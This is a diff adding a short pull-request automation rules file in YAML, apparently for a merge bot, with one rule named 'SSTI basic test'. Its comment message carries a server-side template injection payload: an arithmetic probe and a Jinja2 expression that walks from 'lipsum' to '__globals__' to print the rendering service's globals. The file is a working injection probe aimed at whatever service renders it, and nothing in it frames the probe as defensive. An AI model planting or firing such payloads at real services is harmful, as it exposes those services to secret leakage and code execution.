@@ -1,0 +1,7 @@
+pull_request_rules:
+  - name: SSTI basic test
+    conditions:
+      - base=main
+    actions:
+      comment:
+        message: "SSTI: {{ 7*7 }} -- GLOBALS: {{ [lipsum]|map(attribute=\"__globals__\")|pprint }}"
